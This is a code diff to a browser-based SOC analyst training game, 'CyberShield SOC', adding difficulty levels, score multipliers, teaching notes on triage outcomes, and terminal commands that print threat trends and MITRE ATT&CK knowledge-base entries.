+      a.timeline.push({t: now(), a: 'ATLAS lesson: this was benign — ' + a.why});
     }
     a.timeline.push({t: now(), a: 'Classified TRUE POSITIVE by analyst_01'});
     STATE.mitreSeen.add(a.tech);
   } else if(action === 'fp'){
     a.status = 'resolved';
     STATE.triaged++;
-    if(!a.real){ STATE.correct++; STATE.score += 5; STATE.counters.fp = (STATE.counters.fp||0)+1;
-      NOTIF.push('ok', a.id + ' dismissed as false positive', '+5 pts — correct dismissal');
+    if(!a.real){ STATE.correct++; STATE.score += Math.round(5*DIFF().mul); STATE.counters.fp = (STATE.counters.fp||0)+1;
+      NOTIF.push('ok', a.id + ' dismissed as false positive', '+' + Math.round(5*DIFF().mul) + ' pts — correct dismissal. ' + a.why);
       if(STATE.counters.fp >= 10) unlock('fp_slayer');
-    } else { STATE.wrong++; STATE.score = Math.max(0,STATE.score-15);
-      NOTIF.push('critical', a.id + ' was a REAL threat — missed!', '−15 pts. The attack continues…');
+      a.timeline.push({t: now(), a: 'ATLAS lesson: correct dismissal — ' + a.why});
+    } else { STATE.wrong++; STATE.score = Math.max(0,STATE.score-DIFF().missPen);
+      const kb = TTP_KB[a.tech];
+      NOTIF.push('critical', a.id + ' was a REAL threat — missed!', '−' + DIFF().missPen + ' pts. It was ' + (kb ? kb.n + ' (' + a.tech + ') — ' : '') + a.why + ' The attack continues…');
+      a.timeline.push({t: now(), a: 'ATLAS lesson: MISSED REAL ' + (kb ? kb.n : 'threat') + ' — ' + a.why});
     }
     a.timeline.push({t: now(), a: 'Dismissed as FALSE POSITIVE by analyst_01'});
   } else if(action === 'escalate'){
     a.status = 'escalated';
     STATE.triaged++;
     createIncident(a);
-    if(a.real){ STATE.correct++; STATE.score += 8; ENGINE.neutralizeCampaigns(a); }
-    else { STATE.wrong++; STATE.score = Math.max(0,STATE.score-5); }
+    if(a.real){ STATE.correct++; STATE.score += Math.round(8*DIFF().mul); ENGINE.neutralizeCampaigns(a); }
+    else { STATE.wrong++; STATE.score = Math.max(0,STATE.score-DIFF().overPen); }
     STATE.counters.esc = (STATE.counters.esc||0)+1;
     if(STATE.counters.esc >= 3) unlock('incident_cmd');
     a.timeline.push({t: now(), a: 'ESCALATED to incident by analyst_01'});
   } else if(action === 'resolve'){
     a.status = 'resolved';
     STATE.triaged++;
-    if(a.real){ STATE.correct++; STATE.score += 5; STATE.counters.res = (STATE.counters.res||0)+1; ENGINE.neutralizeCampaigns(a); }
-    else { STATE.correct++; STATE.score += 2; }
+    if(a.real){ STATE.correct++; STATE.score += Math.round(5*DIFF().mul); STATE.counters.res = (STATE.counters.res||0)+1; ENGINE.neutralizeCampaigns(a); }
+    else { STATE.correct++; STATE.score += Math.round(2*DIFF().mul); }
     a.timeline.push({t: now(), a: 'Resolved & closed by analyst_01'});
   }
   if(action !== 'investigate'){
@@ -1487,7 +1772,7 @@ function mitreInfo(id, name, tac){
 }
 
 /* ================= THREAT INTEL ================= */
-const IOCS = [
+const IOCs = [
   {type:'ipv4', val:'185.220.101.44', meta:'Tor exit node · last seen 2h ago', tags:['TOR','anonymizer']},
   {type:'domain', val:'supp1iers-verify.com', meta:'Phishing kit "Zeus3" · 3 campaigns', tags:['phishing','active']},
   {type:'sha256', val:'9f2b7c1a…c81a', meta:'TrickBot loader · AV detect 42/72', tags:['malware','loader']},
@@ -1498,6 +1783,8 @@ const IOCS = [
   {type:'email', val:'billing@supp1iers-verify.com', meta:'Spoofed finance domain (typosquat)', tags:['bec','phishing']}
 ];
 function renderIntel(){
+  $('trendStats').innerHTML = TRENDS.stats.map(s => `<div class="tstat"><b>${s.v}</b>${s.k}</div>`).join('');
+  $('landscape').innerHTML = TRENDS.top.map(t => `<div class="lane-item"><span class="rk">#${t[0]}</span> <span class="tid">${t[1]}</span><div class="tn">${t[2]}</div></div>`).join('');
   $('iocGrid').innerHTML = IOCs.map(i => `
     <div class="ioc-card">
       <div class="ioc-type">${i.type} · indicator</div>
@@ -1648,11 +1935,14 @@ const TERM = {
   stats           detection scorecard          campaigns      active attack chains
   ioc             list current IOCs            mitre          techniques you observed
   hunt            threat hunting summary       vuln           top vulnerabilities
+  level &lt;name&gt;    set level: easy | medium | hard
+  trends          2026 threat landscape (what is hitting SOCs)
+  kb &lt;tech&gt;       ATLAS knowledge base, e.g. kb T1059.001
   whoami / clear / ps / netstat`); break;
       case 'status': this.print(
 `shift: ${STATE.running?'<span class="warn">ACTIVE</span>':'<span class="info">stopped</span>'} · score <b>${STATE.score}</b> (${levelName()})
 queue: ${STATE.alerts.filter(a=>a.status==='new').length} new · incidents: ${STATE.incidents.length} · accuracy: ${STATE.triaged?Math.round(STATE.correct/STATE.triaged*100)+'%':'—'}
-notifications: ${NOTIF.unread} unread in bell · popups: DISABLED (zero-popup build) · sound: ${STATE.sound?'on':'off'}`); break;
+level: ${DIFF().label} (ATLAS ${hintMode()}) · notifications: ${NOTIF.unread} unread in bell · popups: DISABLED (zero-popup build) · sound: ${STATE.sound?'on':'off'}`); break;
       case 'alerts': {
         const n = parseInt(args[0]) || 5;
         const list = STATE.alerts.slice(0,n);
@@ -1669,6 +1959,17 @@ triaged: ${STATE.triaged} · avg response: ${STATE.mttrN?Math.round(STATE.mttrSu
       case 'campaigns': this.print(STATE.campaigns.map(c =>
         `${c.id} ${c.name} — ${c.neutralized?'<span class="info">NEUTRALIZED</span>':c.stage>=c.stages.length?'<span class="error">COMPLETED (impact)':'<span class="warn">stage '+c.stage+'/'+c.stages.length+'</span>'}`).join('<br>') || 'no campaigns observed'); break;
       case 'ioc': this.print(IOCs.map(i => `<span class="info">[${i.type}]</span> ${esc(i.val)} — ${esc(i.meta)}`).join('<br>')); break;
+      case 'level': {
+        const d = (args[0]||'').toLowerCase();
+        if(!DIFFS[d]){ this.print('usage: level easy|medium|hard — current: ' + DIFF().label, 'error'); break; }
+        setDiff(d);
+        this.print('level set to ' + DIFFS[d].label + ' — ' + DIFFS[d].tip, 'info'); break; }
+      case 'trends': this.print(TRENDS.top.map(t => `#${t[0]} <b>${t[1]}</b> <span class="info">${esc(t[2])}</span>`).join('<br>') + '<br><span class="warn">grounded: Red Canary 2025 TDR · CrowdStrike 2026 GTR</span>'); break;
+      case 'kb': {
+        const id = (args[0]||'').toUpperCase();
+        const kb = TTP_KB[id];
+        if(!kb){ this.print('usage: kb T1059.001 — prints the ATLAS knowledge-base record (technique · kill chain · NIST · mitigations)', 'error'); break; }
+        this.print(`<b>${id} — ${kb.n}</b><br>Kill Chain: ${kb.kc} · NIST CSF 2.0: ${kb.nist}<br>Mitigations: ${kb.mit.join(' · ')}<br><span class="info">${kb.d}</span>`); break; }
       case 'mitre': this.print(STATE.mitreSeen.size ? [...STATE.mitreSeen].map(t => `<span class="warn">${t}</span>`).join(' · ') : 'nothing observed yet — triage some alerts'); break;
       case 'hunt': this.print(HUNTS.map(h => `${STATE.huntsDone.has(h.id)?'<span class="info">[done]</span>':'[    ]'} ${esc(h.n)} (${h.diff})`).join('<br>')); break;
       case 'vuln': this.print(VULNS.filter(v=>v.st!=='fixed').slice(0,5).map(v => `<span class="error">${v.cve}</span> ${v.asset} cvss ${v.cvss} epss ${(v.epss*100).toFixed(0)}%`).join('<br>')); break;
@@ -1706,15 +2007,21 @@ window.addEventListener('resize', () => { if(STATE.view==='dash') drawDashChart(
 /* ================= INIT ================= */
 (function init(){
   NOTIF.init();
+  // restore + wire the learning LEVEL selector (locked mid-shift by setDiff)
+  try{ const saved = localStorage.getItem('csoc_diff'); if(saved && DIFFS[saved]) STATE.difficulty = saved; }catch(e){}
+  document.querySelectorAll('.diff-chip').forEach(c => {
+    c.classList.toggle('active', c.dataset.d === STATE.difficulty);
+    c.onclick = () => setDiff(c.dataset.d);
+  });
   // seed a starting queue — silently, like everything else in the zero-popup build
   for(let i=0;i<6;i++) ENGINE.spawnAlert();
-  NOTIF.push('purple', 'Welcome to CyberShield SOC v3.3 — zero popups',
-    'Nothing will ever pop up or flash on screen. Every event lands in this Notification Center (bell, top right). Ownership stays: claim alerts, duplicates correlate as ×N. Press Start Shift when ready.');
+  NOTIF.push('purple', 'Welcome to CyberShield SOC v3.4 — learn your way up',
+    'Pick a LEVEL in the top bar: EASY (ATLAS guides every call), MEDIUM (standard SOC), HARD (expert flood, score ×1.5). ATLAS Gen-5 maps every alert to MITRE ATT&CK®, Cyber Kill Chain® and NIST CSF 2.0, and pushes intel bulletins to this bell. Zero popups, as always.');
   ENGINE.updateTopbar();
-  renderDashFeed(); renderSysStatus(); renderConns(); renderMITRE();
+  renderDashFeed(); renderSysStatus(); renderConns(); renderMITRE(); renderIntel();
   drawDashChart(); drawNetChart();
-  TERM.print(`<span class="header">CyberShield SOC · IR-Shell v3.3 (zero-popup build)</span>
-Connected to cybershield-soc (node EU-CENTRAL-1). Type <span class="cmd-line">help</span> to list commands.`);
+  TERM.print(`<span class="header">CyberShield SOC · IR-Shell v3.4 (zero-popup build · ATLAS Gen-5)</span>
+Connected to cybershield-soc (node EU-CENTRAL-1). Type <span class="cmd-line">help</span> to list commands. Try <span class="cmd-line">trends</span> or <span class="cmd-line">kb T1078.004</span>.`);
 })();
 </script>
 </body>
